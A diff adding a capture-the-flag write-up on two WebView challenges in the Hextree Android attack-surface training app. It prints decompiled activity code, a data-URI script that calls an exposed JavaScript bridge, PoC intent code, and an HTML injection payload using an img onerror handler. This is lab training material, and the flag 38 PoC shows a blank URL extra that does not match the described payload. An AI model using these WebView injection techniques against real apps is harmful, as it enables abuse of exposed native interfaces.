@@ -2291,3 +2291,126 @@ HXT{only-one-running-service-1hasu}
 ```
 
 **Flag:** `HXT{only-one-running-service-1hasu}`
+
+
+# WebViews and CustomTabs
+
+# Flag 38
+
+I started by analysing the jadx code of the flag38webviewsactivity and in that it shows there exists a url which can be altered, by sending an intent to this activity with extra as the url.
+I noticed that there is a webview which registers a javascript interface and exposes 2 native methods given .
+```java
+public void onCreate(Bundle bundle) {
+        super.onCreate(bundle);
+        EdgeToEdge.enable(this);
+        setContentView(R.layout.activity_web_view);
+        String stringExtra = getIntent().getStringExtra("URL");
+        if (stringExtra == null) {
+            stringExtra = "file:///android_asset/flag38.html";
+        }
+        ((TextView) findViewById(R.id.txt_webview_header)).setText(getClass().getSimpleName());
+        ((TextView) findViewById(R.id.txt_webview_subtitle)).setText(stringExtra);
+        final WebView webView = (WebView) findViewById(R.id.main_webview);
+        webView.getSettings().setJavaScriptEnabled(true);
+        webView.addJavascriptInterface(new JsObject(), "hextree");
+        webView.loadUrl(stringExtra);
+```
+```java
+@JavascriptInterface
+        public void toastDemo() {
+            Toast.makeText(Flag38WebViewsActivity.this.getApplicationContext(), "Called from WebView", 0).show();
+        }
+
+        @JavascriptInterface
+        public String success(boolean z) {
+            if (z) {
+                Flag38WebViewsActivity.this.success();
+                return "success(true)";
+            }
+            return "success(Boolean secret) requires `true` parameter";
+        }
+```
+To get to success i needed to make website with the javascript code which could exploit this vulnerability.
+For making a website with that i just needed to type the data uri in the browser to create an arbitrary html doc.
+so i used this script tag in the browser :
+```
+data:text/html,<script>window.hextree.success(true)</script>
+```
+
+and thus I just needed to put this website as an extra with the intent used before .
+I used the following ocde on my PoC app to do so:
+```java
+        Button btn = findViewById(R.id.btn_launch_activity);
+
+        btn.setOnClickListener(v -> {
+            Intent intent = new Intent();
+            intent.setClassName("io.hextree.attacksurface","io.hextree.attacksurface.webviews.Flag38WebViewsActivity");
+            intent.putExtra("URL"," ");
+            startActivity(intent);
+
+        });
+```
+Thus when i pressed the buttton i got the flag.
+Flag : ```HXT{call-from-js-1vsa91b}```
+
+# Flag 39
+Like usual I started with reading the code of webviewsactivity from jadx.The change i noticed from last challenge was that here the url doesnt depend on the extra of the intent. Here the 
+url is fixed to the flag39.html file which is present in the assets itself. And like the previous level this one too had the javascript interface with the method success. 
+The extra "NAME" of the intent is stored in the json object.This webview object is initialised with the json object. This extra from the intent is then called in the script tag of the 
+flag39.html file.
+These are known from the following code:
+```java
+public void onCreate(Bundle bundle) {
+        super.onCreate(bundle);
+        EdgeToEdge.enable(this);
+        setContentView(R.layout.activity_web_view);
+        final JSONObject jSONObject = new JSONObject();
+        String stringExtra = getIntent().getStringExtra("NAME");
+        ((TextView) findViewById(R.id.txt_webview_header)).setText(getClass().getSimpleName());
+        ((TextView) findViewById(R.id.txt_webview_subtitle)).setText("file:///android_asset/flag39.html");
+        final WebView webView = (WebView) findViewById(R.id.main_webview);
+        webView.setWebViewClient(new WebViewClient() { // from class: io.hextree.attacksurface.webviews.Flag39WebViewsActivity.1
+            @Override // android.webkit.WebViewClient
+            public void onPageFinished(WebView webView2, String str) {
+                super.onPageFinished(webView2, str);
+                Log.i("Flag39", "init");
+                webView.evaluateJavascript("initApp(" + jSONObject.toString() + ")", null);
+            }
+        });
+        webView.getSettings().setJavaScriptEnabled(true);
+        webView.addJavascriptInterface(new JsObject(), "hextree");
+        webView.loadUrl("file:///android_asset/flag39.html");
+```
+```HTML
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Flag39 WebView Demo</title>
+</head>
+<body>
+<h1>Flag39 WebView Demo</h1>
+<div id="hello_name">loading...</div>
+<script>
+function initApp(obj) {
+    console.log(JSON.stringify(obj));
+    window.hello_name.innerHTML = `Hello <b>${obj.name}</b>`;
+}
+</script>
+</body>
+</html>
+```
+From this I understood I had to call the hextree.success() in the stringextra using HTML injection.For that i used the following code in my PoC app:   
+```java
+        btn.setOnClickListener(v -> {
+            Intent intent = new Intent();
+            intent.setClassName("io.hextree.attacksurface","io.hextree.attacksurface.webviews.Flag39WebViewsActivity");
+            intent.putExtra("NAME","</b><img src=x onerror=\"hextree.success()\">");
+            startActivity(intent);
+```
+We are using img tag here as normal call() here would just be considered as text or inside the b tag.Thus we call the success inside the onerror attribute in the img tag and make sure 
+the error occurs.
+
+Thus I got the Flag: 
+Flag:```HXT{webview-xss-1hsa1njs}```
+
